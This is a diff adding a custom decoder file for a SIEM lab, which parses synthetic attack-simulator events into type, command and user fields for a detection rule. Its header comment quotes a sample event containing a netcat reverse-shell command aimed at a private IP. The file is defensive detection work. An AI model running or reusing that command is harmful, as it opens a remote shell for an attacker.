@@ -1,0 +1,21 @@
+<!--
+  SIEM-in-a-box custom decoder.
+  Mounted into the manager at /var/ossec/etc/decoders/local_decoder.xml.
+
+  Parses the attack simulator's synthetic events, which look like:
+
+    SIMEVENT suspicious_process cmd="nc -e /bin/sh 10.0.0.9 4444" user=root
+
+  The parent decoder matches the "SIMEVENT" prefix; the child extracts the
+  event type, command, and user into fields used by rule 100020.
+-->
+
+<decoder name="siem_sim">
+  <prematch>^SIMEVENT </prematch>
+</decoder>
+
+<decoder name="siem_sim_fields">
+  <parent>siem_sim</parent>
+  <regex>^SIMEVENT (\S+) cmd="([^"]*)" user=(\S+)</regex>
+  <order>sim_type, sim_cmd, sim_user</order>
+</decoder>
